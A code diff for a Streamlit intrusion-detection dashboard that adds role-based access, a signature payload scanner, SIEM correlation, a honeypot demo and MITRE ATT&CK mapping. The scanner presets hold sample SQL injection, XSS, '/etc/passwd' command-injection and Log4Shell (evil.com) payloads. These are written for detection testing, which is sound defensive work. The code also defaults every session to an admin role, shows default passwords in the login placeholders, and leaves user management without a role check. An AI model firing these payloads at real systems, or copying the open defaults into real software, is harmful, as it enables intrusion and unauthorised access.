@@ -143,13 +143,26 @@ section[data-testid="stSidebar"] > div {{ padding-top: 0 !important; }}
 .alert-time  {{ font-size: 0.68rem; color: {TEXT_SEC}; margin-top: 2px; }}
 /* ── Top nav bar ── */
 .topbar {{
-    background: {CARD_BG}; border-bottom: 1px solid {BORDER};
-    padding: 12px 24px; display: flex; align-items: center;
-    justify-content: space-between; margin-bottom: 20px;
+    background: {CARD_BG};
+    border: 1px solid {BORDER};
+    border-top: 3px solid {CYAN};
+    padding: 12px 20px; display: flex; align-items: center;
+    justify-content: space-between; margin-bottom: 0;
     border-radius: 10px;
 }}
 .topbar-title {{ font-size: 1.1rem; font-weight: 700; color: {TEXT_PRI}; }}
 .topbar-right {{ display: flex; align-items: center; gap: 16px; color: {TEXT_SEC}; font-size: 0.8rem; }}
+[data-testid="stPopover"] > button,
+[data-testid="stSelectbox"] [data-baseweb="select"] > div {{
+    background-color: {CARD_BG} !important;
+    border: 1px solid {BORDER} !important;
+    color: {TEXT_PRI} !important;
+    border-radius: 8px !important;
+}}
+[data-testid="stPopover"] > button:hover {{
+    border-color: {CYAN} !important;
+    color: {CYAN} !important;
+}}
 /* ── Log table ── */
 .log-table {{
     width: 100%; border-collapse: collapse;
@@ -321,19 +334,22 @@ with st.sidebar:
     </div>
     """, unsafe_allow_html=True)
 
-    if "nav_page" not in st.session_state:
-        st.session_state["nav_page"] = "🏠  Dashboard"
+    from src.utils.audit_db import ROLE_PERMISSIONS, verify_login, log_event
+    if "auth_user" not in st.session_state:
+        st.session_state["auth_user"] = "admin"
+        st.session_state["auth_role"] = "L3 Admin"
 
-    page = st.radio("", [
-        "🏠  Dashboard",
-        "📊  Traffic Analysis",
-        "🛡️  Threats & Alerts",
-        "🌐  Geo Map",
-        "📋  Traffic Logs",
-        "🤖  Train Models",
-        "🔍  Live Predict",
-        "⚙️  Settings",
-    ], key="nav_page", label_visibility="collapsed")
+    current_role = st.session_state["auth_role"]
+    allowed_pages = ROLE_PERMISSIONS.get(current_role, ROLE_PERMISSIONS["L1 Analyst"])["pages"]
+
+    if "pending_nav_page" in st.session_state:
+        st.session_state["nav_page"] = st.session_state.pop("pending_nav_page")
+
+    if "nav_page" not in st.session_state or st.session_state["nav_page"] not in allowed_pages:
+        st.session_state["nav_page"] = allowed_pages[0]
+
+    page = st.radio("", allowed_pages, key="nav_page", label_visibility="collapsed")
+    st.caption(f"🔐 Access: **{ROLE_PERMISSIONS.get(current_role, {}).get('tier', current_role)}**")
 
     cicids_count = len(list((DATA_DIR / "cicids2017").glob("*.csv"))) if (DATA_DIR / "cicids2017").exists() else 0
     st.markdown(f"""
@@ -355,19 +371,15 @@ with st.sidebar:
     </div>
     """, unsafe_allow_html=True)
 
-    if "auth_user" not in st.session_state:
-        st.session_state["auth_user"] = "admin"
-        st.session_state["auth_role"] = "Admin"
-
     with st.expander(f"👤 {st.session_state['auth_user']} ({st.session_state['auth_role']})", expanded=False):
-        from src.utils.audit_db import verify_login, log_event
-        u_in = st.text_input("Username", value="admin", key="rbac_u")
-        p_in = st.text_input("Password", type="password", placeholder="admin123 / analyst123", key="rbac_p")
+        u_in = st.text_input("Username", value=st.session_state["auth_user"], key="rbac_u")
+        p_in = st.text_input("Password", type="password", placeholder="admin123 / resp123 / analyst123", key="rbac_p")
         if st.button("Switch Account", key="rbac_btn", use_container_width=True):
             ok, role = verify_login(u_in, p_in)
             if ok:
                 st.session_state["auth_user"] = u_in.strip().lower()
                 st.session_state["auth_role"] = role
+                st.session_state["pending_nav_page"] = "🏠  Dashboard"
                 log_event(st.session_state["auth_user"], "LOGIN", action_taken=f"Role={role}")
                 st.success(f"Signed in as {role}")
                 st.rerun()
@@ -407,9 +419,10 @@ def top_nav(title, subtitle=""):
     if "time_range" not in st.session_state:
         st.session_state["time_range"] = "Last 24 Hours"
     auth_user = st.session_state.get("auth_user", "admin").title()
-    auth_role = st.session_state.get("auth_role", "Admin")
+    auth_role = st.session_state.get("auth_role", "L3 Admin")
+    role_clr = CYAN if "L3" in auth_role else (ORANGE if "L2" in auth_role else YELLOW)
 
-    col_bar, col_time, col_bell, col_user = st.columns([5.5, 1.7, 1.4, 1.4])
+    col_bar, col_time, col_bell, col_user = st.columns([5.2, 1.8, 1.5, 1.5], vertical_alignment="center")
     with col_bar:
         st.markdown(f"""
         <div class="topbar" style="margin-bottom:0;">
@@ -418,6 +431,7 @@ def top_nav(title, subtitle=""):
             {'<div style="font-size:0.72rem;color:'+TEXT_SEC+';">'+subtitle+'</div>' if subtitle else ''}
           </div>
           <div class="topbar-right">
+            <span class="badge" style="border:1px solid {role_clr};color:{role_clr};">{auth_role}</span>
             <span>🕐 {now}</span>
           </div>
         </div>""", unsafe_allow_html=True)
@@ -443,12 +457,13 @@ def top_nav(title, subtitle=""):
             st.markdown(f"**Signed in as:** `{auth_user}`  \n**Role:** `{auth_role}`")
             from src.utils.audit_db import verify_login, log_event
             u_top = st.text_input("Username", value=auth_user.lower(), key=f"top_u_{title}")
-            p_top = st.text_input("Password", type="password", placeholder="admin123 / analyst123", key=f"top_p_{title}")
+            p_top = st.text_input("Password", type="password", placeholder="admin123 / resp123 / analyst123", key=f"top_p_{title}")
             if st.button("Switch Account", key=f"top_sw_{title}", use_container_width=True):
                 ok, role = verify_login(u_top, p_top)
                 if ok:
                     st.session_state["auth_user"] = u_top.strip().lower()
                     st.session_state["auth_role"] = role
+                    st.session_state["pending_nav_page"] = "🏠  Dashboard"
                     log_event(st.session_state["auth_user"], "LOGIN", action_taken=f"Role={role}")
                     st.success(f"Signed in as {role}")
                     st.rerun()
@@ -631,9 +646,12 @@ if page == "🏠  Dashboard":
               </div>
             </div>""", unsafe_allow_html=True)
         st.markdown("</div>", unsafe_allow_html=True)
-        if st.button("View all alerts →", key="view_all_alerts_btn", use_container_width=True):
-            st.session_state["nav_page"] = "🛡️  Threats & Alerts"
-            st.rerun()
+        if st.session_state.get("auth_role") in ("L2 Responder", "L3 Admin"):
+            if st.button("View all alerts →", key="view_all_alerts_btn", use_container_width=True):
+                st.session_state["pending_nav_page"] = "🛡️  Threats & Alerts"
+                st.rerun()
+        else:
+            st.caption("🔒 Full Incident Response (Threats & Alerts) requires L2 Responder or L3 Admin.")
 
     with col_health:
         health_score = 94
@@ -925,22 +943,23 @@ elif page == "🛡️  Threats & Alerts":
         st.markdown("</div>", unsafe_allow_html=True)
 
     with col_ips_mgr:
-        from src.utils.audit_db import block_ip, unblock_ip, get_blocked_ips
+        from src.utils.audit_db import block_ip, unblock_ip, get_blocked_ips, ROLE_PERMISSIONS
         st.markdown(f'<div class="panel"><div class="panel-title">🛑 Active IPS Blocklist</div>', unsafe_allow_html=True)
         ips_ip = st.text_input("Target IP", value="192.168.1.45", key="ips_ip")
         ips_rsn = st.text_input("Reason", value="PortScan / DoS", key="ips_rsn")
+        can_blk = ROLE_PERMISSIONS.get(st.session_state.get("auth_role", ""), {}).get("can_block_ip", False)
         b1, b2 = st.columns(2)
         with b1:
             if st.button("Block IP", key="blk_btn", use_container_width=True):
-                if st.session_state.get("auth_role") != "Admin":
-                    st.error("Admin role required to block IPs.")
+                if not can_blk:
+                    st.error("L2 Responder or L3 Admin role required to block IPs.")
                 else:
                     block_ip(ips_ip, ips_rsn, blocked_by=st.session_state.get("auth_user", "admin"))
                     st.success(f"Blocked {ips_ip}")
         with b2:
             if st.button("Unblock IP", key="unblk_btn", use_container_width=True):
-                if st.session_state.get("auth_role") != "Admin":
-                    st.error("Admin role required to unblock IPs.")
+                if not can_blk:
+                    st.error("L2 Responder or L3 Admin role required to unblock IPs.")
                 else:
                     unblock_ip(ips_ip, unblocked_by=st.session_state.get("auth_user", "admin"))
                     st.info(f"Unblocked {ips_ip}")
@@ -965,6 +984,210 @@ elif page == "🛡️  Threats & Alerts":
                 f'<b>Notes:</b> {", ".join(dres["reasons"])}</div>',
                 unsafe_allow_html=True,
             )
+        st.markdown("</div>", unsafe_allow_html=True)
+
+    # ── Hybrid Security Layer: Signature DPI, SIEM Correlation & Honeypot ─────
+    st.markdown("<div style='height:12px'></div>", unsafe_allow_html=True)
+    col_dpi, col_siem, col_hp = st.columns(3)
+
+    with col_dpi:
+        from src.utils.signature_engine import inspect_payload_signatures
+        st.markdown(f'<div class="panel"><div class="panel-title">🔬 Signature DPI Scanner</div>', unsafe_allow_html=True)
+        dpi_preset = st.selectbox(
+            "Sample Payload",
+            ["Custom", "SQL Injection", "XSS", "OS Command Injection", "Log4Shell", "Benign Request"],
+            key="dpi_preset",
+        )
+        preset_map = {
+            "SQL Injection": "GET /login?user=admin' OR 1=1-- HTTP/1.1",
+            "XSS": "<script>alert(document.cookie)</script>",
+            "OS Command Injection": "ping 127.0.0.1; cat /etc/passwd",
+            "Log4Shell": "${jndi:ldap://evil.com/a}",
+            "Benign Request": "GET /index.html HTTP/1.1",
+        }
+        dpi_payload = st.text_area(
+            "Payload / HTTP Request",
+            value=preset_map.get(dpi_preset, "GET /login?user=admin' OR 1=1-- HTTP/1.1"),
+            height=70,
+            key="dpi_txt",
+        )
+        dpi_syn = st.number_input("SYN Rate (pkts/s)", 0, 5000, 5, key="dpi_syn")
+        if st.button("Scan Payload", key="dpi_btn", use_container_width=True):
+            sres = inspect_payload_signatures(dpi_payload, syn_count=dpi_syn)
+            if sres["is_malicious"]:
+                st.error(f"🚨 {sres['match_count']} Signature(s) Matched ({sres['highest_severity']})")
+                for m in sres["matched_rules"]:
+                    st.caption(f"• `{m['rule_id']}` **{m['name']}** (`{m['mitre_id']}`)")
+            else:
+                st.success("✅ Clean payload — no known attack signatures matched.")
+        st.markdown("</div>", unsafe_allow_html=True)
+
+    with col_siem:
+        from src.utils.signature_engine import correlate_siem_events
+        from src.utils.audit_db import get_audit_logs
+        st.markdown(f'<div class="panel"><div class="panel-title">🔗 SIEM Kill-Chain Correlator</div>', unsafe_allow_html=True)
+        siem_mode = st.radio("Event Source", ["Live Audit DB", "Simulated Attack Chain"], horizontal=True, key="siem_src")
+        if st.button("Correlate Events", key="siem_btn", use_container_width=True):
+            if siem_mode == "Live Audit DB":
+                ev_df = get_audit_logs(limit=200)
+            else:
+                ev_df = pd.DataFrame([
+                    {"source_ip": "185.23.44.12", "prediction": "Probe"},
+                    {"source_ip": "185.23.44.12", "prediction": "Brute Force"},
+                    {"source_ip": "185.23.44.12", "prediction": "DoS"},
+                    {"source_ip": "10.0.0.5", "prediction": "Normal"},
+                ])
+            incidents = correlate_siem_events(ev_df)
+            if not incidents:
+                st.info("No multi-stage kill-chain incidents detected.")
+            else:
+                for inc in incidents:
+                    st.error(f"🔥 **{inc['source_ip']}** ({inc['kill_chain_severity']})")
+                    st.caption(f"Stages: {' → '.join(inc['stages_observed'])} ({inc['event_count']} events)")
+        st.markdown("</div>", unsafe_allow_html=True)
+
+    with col_hp:
+        from src.utils.signature_engine import HONEYPOT_DECOY_PORTS, record_honeypot_hit
+        from src.utils.audit_db import log_event
+        st.markdown(f'<div class="panel"><div class="panel-title">🍯 Honeypot Decoy Trap</div>', unsafe_allow_html=True)
+        hp_ip = st.text_input("Attacker IP", value="194.26.135.84", key="hp_ip")
+        hp_port = st.selectbox(
+            "Decoy Service Port",
+            list(HONEYPOT_DECOY_PORTS.keys()),
+            format_func=lambda p: f"{p} ({HONEYPOT_DECOY_PORTS[p]})",
+            key="hp_port",
+        )
+        if st.button("Simulate Trap Hit", key="hp_btn", use_container_width=True):
+            hit = record_honeypot_hit(hp_ip, hp_port, payload="root / admin123")
+            log_event(
+                username=st.session_state.get("auth_user", "admin"),
+                event_type="HONEYPOT_HIT",
+                source_ip=hit["source_ip"],
+                prediction=hit["decoy_service"],
+                confidence=1.0,
+                mitre_id=hit["mitre_id"],
+                action_taken="TRAP_LOGGED",
+            )
+            st.warning(f"🍯 Trapped **{hit['source_ip']}** on `{hit['decoy_port']}` ({hit['decoy_service']}) — logged to Audit DB.")
+        st.markdown("</div>", unsafe_allow_html=True)
+
+
+# ══════════════════════════════════════════════════════════════════════════════
+#  PAGE: MITRE ATT&CK
+# ══════════════════════════════════════════════════════════════════════════════
+elif page == "🎯  MITRE ATT&CK":
+    top_nav("MITRE ATT&CK Threat Mapping", "Enterprise ATT&CK Matrix mapped to NIDS detections (attack.mitre.org)")
+
+    from src.utils.mitre_mapping import MITRE_MAP, get_mitre_info, get_mitre_matrix_summary
+    from src.utils.audit_db import get_audit_logs
+
+    matrix = get_mitre_matrix_summary()
+    df_audit = get_audit_logs(limit=200)
+    mapped_hits = df_audit[df_audit["mitre_id"].fillna("").str.startswith("T")] if not df_audit.empty else pd.DataFrame()
+
+    # ── Top KPIs ──────────────────────────────────────────────────────────────
+    k1, k2, k3, k4 = st.columns(4)
+    crit_cnt = sum(1 for k, v in MITRE_MAP.items() if k != "Normal" and v["severity"] == "CRITICAL")
+    with k1: st.markdown(kpi_card("Tactics Covered",   str(len(matrix)), "Enterprise ATT&CK", "pos", "🎯", "cyan"),   unsafe_allow_html=True)
+    with k2: st.markdown(kpi_card("Attack Classes",    str(len(MITRE_MAP)-1), "NSL-KDD + CICIDS", "pos", "🧩", "purple"), unsafe_allow_html=True)
+    with k3: st.markdown(kpi_card("Critical Techniques", str(crit_cnt), "High-Impact TTPs", "neg", "🔥", "red"),    unsafe_allow_html=True)
+    with k4: st.markdown(kpi_card("Live Audit Hits",   str(len(mapped_hits)), "Logged in SQLite", "pos", "📜", "green"),  unsafe_allow_html=True)
+
+    st.markdown("<div style='height:14px'></div>", unsafe_allow_html=True)
+
+    # ── Visual MITRE ATT&CK Matrix ────────────────────────────────────────────
+    st.markdown(f"""
+    <div class="panel">
+      <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:12px;">
+        <span class="panel-title" style="margin:0">🗺️ MITRE ATT&amp;CK Enterprise Matrix (Network Intrusion Coverage)</span>
+        <a href="https://attack.mitre.org/" target="_blank" style="font-size:0.75rem;color:{CYAN};text-decoration:none;">
+          attack.mitre.org ↗
+        </a>
+      </div>
+    </div>""", unsafe_allow_html=True)
+
+    m_cols = st.columns(len(matrix))
+    for col, tac in zip(m_cols, matrix):
+        with col:
+            cards_html = ""
+            for atk in tac["attacks"]:
+                info = get_mitre_info(atk)
+                sev_clr = {"CRITICAL": RED, "HIGH": ORANGE, "MEDIUM": YELLOW}.get(info["severity"], CYAN)
+                url = info.get("url", "https://attack.mitre.org/")
+                cards_html += (
+                    f'<a href="{url}" target="_blank" style="text-decoration:none;display:block;">'
+                    f'<div style="background:{CARD_ALT};border:1px solid {BORDER};border-left:3px solid {sev_clr};'
+                    f'border-radius:6px;padding:8px;margin-bottom:8px;">'
+                    f'<div style="font-size:0.68rem;color:{CYAN};font-weight:700;">{info["technique_id"]}</div>'
+                    f'<div style="font-size:0.74rem;color:{TEXT_PRI};font-weight:600;margin:2px 0;">{atk}</div>'
+                    f'<div style="font-size:0.65rem;color:{TEXT_SEC};">{info["technique"]}</div>'
+                    f'</div></a>'
+                )
+            tactic_box = (
+                f'<div style="background:{CARD_BG};border:1px solid {BORDER};border-radius:8px;padding:10px;min-height:210px;">'
+                f'<div style="font-size:0.65rem;color:{PURPLE};font-weight:700;">{tac["tactic_id"]}</div>'
+                f'<div style="font-size:0.78rem;color:{TEXT_PRI};font-weight:700;'
+                f'border-bottom:1px solid {BORDER};padding-bottom:6px;margin-bottom:8px;">{tac["tactic"]}</div>'
+                f'{cards_html}</div>'
+            )
+            st.markdown(tactic_box, unsafe_allow_html=True)
+
+    st.markdown("<div style='height:14px'></div>", unsafe_allow_html=True)
+
+    # ── Interactive Threat Lookup + Tactic Hit Chart ──────────────────────────
+    col_map_l, col_map_r = st.columns([5, 5])
+
+    with col_map_l:
+        st.markdown(f'<div class="panel"><div class="panel-title">🔎 Threat-to-MITRE Technique Inspector</div>',
+                    unsafe_allow_html=True)
+        atk_choice = st.selectbox(
+            "Select Detected Threat / Attack Class",
+            [k for k in MITRE_MAP.keys() if k != "Normal"],
+            key="mitre_sel",
+        )
+        custom_lbl = st.text_input("Or enter custom alert label (optional)", placeholder="e.g. PortScan, DoS, Brute Force", key="mitre_cust")
+        target_lbl = custom_lbl.strip() if custom_lbl.strip() else atk_choice
+        minfo = get_mitre_info(target_lbl)
+        s_clr = {"CRITICAL": RED, "HIGH": ORANGE, "MEDIUM": YELLOW}.get(minfo["severity"], CYAN)
+        st.markdown(f"""
+        <div style="background:{CARD_ALT};border:1px solid {BORDER};border-left:4px solid {s_clr};
+             border-radius:8px;padding:14px;margin-top:8px;font-size:0.82rem;">
+          <div style="display:flex;justify-content:space-between;align-items:center;">
+            <span style="font-size:1rem;font-weight:700;color:{CYAN};">{minfo['technique_id']} — {minfo['technique']}</span>
+            <span class="badge" style="border:1px solid {s_clr};color:{s_clr};">{minfo['severity']}</span>
+          </div>
+          <div style="color:{TEXT_SEC};margin:6px 0;"><b>Tactic:</b> {minfo['tactic']}</div>
+          <div style="color:{TEXT_SEC};margin:6px 0;"><b>Data Sources:</b> {minfo.get('data_sources', 'Network Traffic Flow')}</div>
+          <div style="color:{TEXT_PRI};margin:8px 0;"><b>🛡️ Recommended Mitigation:</b> {minfo['mitigation']}</div>
+          <a href="{minfo.get('url', 'https://attack.mitre.org/')}" target="_blank" style="color:{CYAN};font-size:0.78rem;">
+            View official documentation on attack.mitre.org ↗
+          </a>
+        </div>""", unsafe_allow_html=True)
+        st.markdown("</div>", unsafe_allow_html=True)
+
+    with col_map_r:
+        st.markdown(f'<div class="panel"><div class="panel-title">📊 Technique Frequency (Audit &amp; Baseline)</div>',
+                    unsafe_allow_html=True)
+        if not mapped_hits.empty:
+            counts = mapped_hits["mitre_id"].value_counts()
+            fig_m = go.Figure(go.Bar(
+                x=counts.index.tolist(), y=counts.values.tolist(),
+                marker=dict(color=CYAN),
+                text=counts.values.tolist(), textposition="outside",
+            ))
+            apply_theme(fig_m, height=250,
+                title=dict(text="Live Audit Detections by MITRE ID", font=dict(color=TEXT_PRI, size=11), x=0))
+        else:
+            demo_ids = ["T1498 (DoS)", "T1046 (Probe)", "T1110 (BruteForce)", "T1190 (Web/R2L)", "T1068 (U2R)"]
+            demo_vals = [247, 89, 67, 34, 12]
+            fig_m = go.Figure(go.Bar(
+                x=demo_ids, y=demo_vals,
+                marker=dict(color=[RED, ORANGE, YELLOW, PURPLE, CYAN]),
+                text=demo_vals, textposition="outside",
+            ))
+            apply_theme(fig_m, height=250,
+                title=dict(text="Baseline Threat Detections by MITRE Technique", font=dict(color=TEXT_PRI, size=11), x=0))
+        st.plotly_chart(fig_m, use_container_width=True, config={"displayModeBar": False})
         st.markdown("</div>", unsafe_allow_html=True)
 
 
@@ -1084,14 +1307,38 @@ elif page == "📋  Traffic Logs":
                     st.warning("No active IP connections/packets found.")
                 else:
                     if (MODELS_DIR / "random_forest.pkl").exists() and (MODELS_DIR / "preprocessor.pkl").exists():
+                        from src.utils.mitre_mapping import get_mitre_info
+                        from src.utils.audit_db import log_event
                         ml_cap = joblib.load(MODELS_DIR / "random_forest.pkl")
                         pr_cap = joblib.load(MODELS_DIR / "preprocessor.pkl")
-                        preds = pr_cap.target_encoder.inverse_transform(ml_cap.predict(pr_p := pr_cap.transform(df_feat)))
-                        df_meta["Action"] = ["ALLOW" if str(p).lower() == "normal" else f"BLOCK ({p})" for p in preds]
+                        preds = pr_cap.target_encoder.inverse_transform(ml_cap.predict(pr_cap.transform(df_feat)))
+                        actions = []
+                        mitre_ids = []
+                        for idx_row, p in enumerate(preds):
+                            m_info = get_mitre_info(p)
+                            m_id = m_info["technique_id"]
+                            mitre_ids.append(m_id)
+                            if str(p).lower() == "normal":
+                                actions.append("ALLOW")
+                            else:
+                                actions.append(f"BLOCK ({p} · {m_id})")
+                                src_ip = str(df_meta.iloc[idx_row]["Source IP"])
+                                log_event(
+                                    username=st.session_state.get("auth_user", "admin"),
+                                    event_type="LIVE_CAPTURE",
+                                    source_ip=src_ip,
+                                    prediction=str(p),
+                                    confidence=1.0,
+                                    mitre_id=m_id,
+                                    action_taken="BLOCK",
+                                )
+                        df_meta["Action"] = actions
+                        df_meta["MITRE"] = mitre_ids
                     else:
                         df_meta["Action"] = "MONITOR"
+                        df_meta["MITRE"] = "—"
                     st.session_state["live_logs_df"] = df_meta
-                    st.success(f"Captured {len(df_meta)} live flows via {capture_mode}.")
+                    st.success(f"Captured {len(df_meta)} live flows via {capture_mode} (auto-mapped to MITRE ATT&CK).")
             except Exception as e:
                 st.error(f"Live capture error: {e}")
 
@@ -1146,7 +1393,7 @@ elif page == "📋  Traffic Logs":
 # ══════════════════════════════════════════════════════════════════════════════
 #  PAGE: TRAIN MODELS
 # ══════════════════════════════════════════════════════════════════════════════
-elif page == "🤖  Train Models":
+elif page == "🧠  Train Models":
     top_nav("Train ML Models", "Configure, train, and save intrusion detection classifiers")
 
     nsl_ready    = (DATA_DIR / "KDDTrain+.txt").exists() and (DATA_DIR / "KDDTest+.txt").exists()
@@ -1170,6 +1417,11 @@ elif page == "🤖  Train Models":
         dataset_choice = st.selectbox("Dataset", ["NSL-KDD", "CICIDS-2017"])
         sample_pct = 100
         if dataset_choice == "CICIDS-2017":
+            if not cicids_ready:
+                st.warning(
+                    "CICIDS-2017 CSVs are not in `data/raw/cicids2017/` yet. "
+                    "Switch to **NSL-KDD** (already downloaded) or place the Kaggle CSVs in `data/raw/cicids2017/`."
+                )
             sample_pct = st.slider("CICIDS-2017 Sample % (for faster training)", 5, 100, 20)
         mode    = st.selectbox("Classification Mode", ["multiclass","binary"])
         balance = st.selectbox("Class Imbalance Handling", ["None","SMOTE","Undersample"])
@@ -1200,6 +1452,15 @@ elif page == "🤖  Train Models":
         st.markdown("</div>", unsafe_allow_html=True)
 
     if st.button("🚀 Start Training Pipeline", type="primary", use_container_width=True):
+        if dataset_choice == "CICIDS-2017" and not cicids_ready:
+            st.error(
+                "❌ No CICIDS-2017 CSV files found in `data/raw/cicids2017/`. "
+                "Please select **NSL-KDD** above (already downloaded) or add the Kaggle CSV files first."
+            )
+            st.stop()
+        if dataset_choice == "NSL-KDD" and not nsl_ready:
+            st.error("❌ NSL-KDD files (`KDDTrain+.txt`, `KDDTest+.txt`) not found in `data/raw/`.")
+            st.stop()
         name_map = {
             "Logistic Regression":"logistic_regression","Decision Tree":"decision_tree",
             "Random Forest":"random_forest","SVM":"svm","KNN":"knn",
@@ -1290,9 +1551,9 @@ elif page == "🤖  Train Models":
 elif page == "🔍  Live Predict":
     top_nav("Live Traffic Prediction", "Classify a network flow in real-time")
 
-    avail = [p.stem for p in MODELS_DIR.glob("*.pkl") if p.stem != "preprocessor"]
+    avail = [p.stem for p in MODELS_DIR.glob("*.pkl") if p.stem not in ("preprocessor", "autoencoder_zeroday")]
     if not avail:
-        st.markdown(f'<div class="panel" style="border-color:{RED};text-align:center;padding:30px;color:{RED};">No trained models found. Go to 🤖 Train Models first.</div>',
+        st.markdown(f'<div class="panel" style="border-color:{RED};text-align:center;padding:30px;color:{RED};">No trained models found. Go to 🧠 Train Models first.</div>',
                     unsafe_allow_html=True)
         st.stop()
 
@@ -1556,6 +1817,37 @@ elif page == "⚙️  Settings":
                 st.markdown(f'<div style="display:flex;justify-content:space-between;padding:6px 0;border-bottom:1px solid {BORDER};font-size:0.8rem;"><span style="color:{CYAN};">✓ {p.stem}</span><span style="color:{TEXT_SEC};">{size}</span></div>',
                             unsafe_allow_html=True)
         st.markdown("</div>", unsafe_allow_html=True)
+
+    # ── SOC User & 3-Tier Role Management (L3 Admin) ──────────────────────────
+    from src.utils.audit_db import SOC_ROLES, create_user, list_users, update_user_role, delete_user
+    st.markdown(f'<div class="panel"><div class="panel-title">👥 SOC User &amp; 3-Tier Role Management</div>',
+                unsafe_allow_html=True)
+    uc1, uc2 = st.columns([5, 5])
+    with uc1:
+        st.markdown("**Create New SOC User**")
+        new_u = st.text_input("New Username", placeholder="e.g. nancy_l2", key="new_u")
+        new_p = st.text_input("New Password", type="password", key="new_p")
+        new_r = st.selectbox("Assign SOC Tier Role", SOC_ROLES, key="new_r")
+        if st.button("➕ Create User", key="crt_u_btn", use_container_width=True):
+            ok_u, msg_u = create_user(new_u, new_p, new_r, created_by=st.session_state.get("auth_user", "admin"))
+            st.success(msg_u) if ok_u else st.error(msg_u)
+    with uc2:
+        st.markdown("**Existing SOC Users & Role Assignment**")
+        df_users = list_users()
+        st.dataframe(df_users, use_container_width=True, height=140)
+        if not df_users.empty:
+            m_u = st.selectbox("Select User", df_users["username"].tolist(), key="mod_u")
+            m_r = st.selectbox("New Role", SOC_ROLES, key="mod_r")
+            b_u1, b_u2 = st.columns(2)
+            with b_u1:
+                if st.button("Update Role", key="upd_r_btn", use_container_width=True):
+                    ok_r, msg_r = update_user_role(m_u, m_r, updated_by=st.session_state.get("auth_user", "admin"))
+                    st.success(msg_r) if ok_r else st.error(msg_r)
+            with b_u2:
+                if st.button("Delete User", key="del_u_btn", use_container_width=True):
+                    ok_d, msg_d = delete_user(m_u, deleted_by=st.session_state.get("auth_user", "admin"))
+                    st.info(msg_d) if ok_d else st.error(msg_d)
+    st.markdown("</div>", unsafe_allow_html=True)
 
     # ── Adversarial Robustness Testing ────────────────────────────────────────
     st.markdown(f'<div class="panel"><div class="panel-title">🛡️ Adversarial Robustness Testing (Evasion Resistance)</div>',
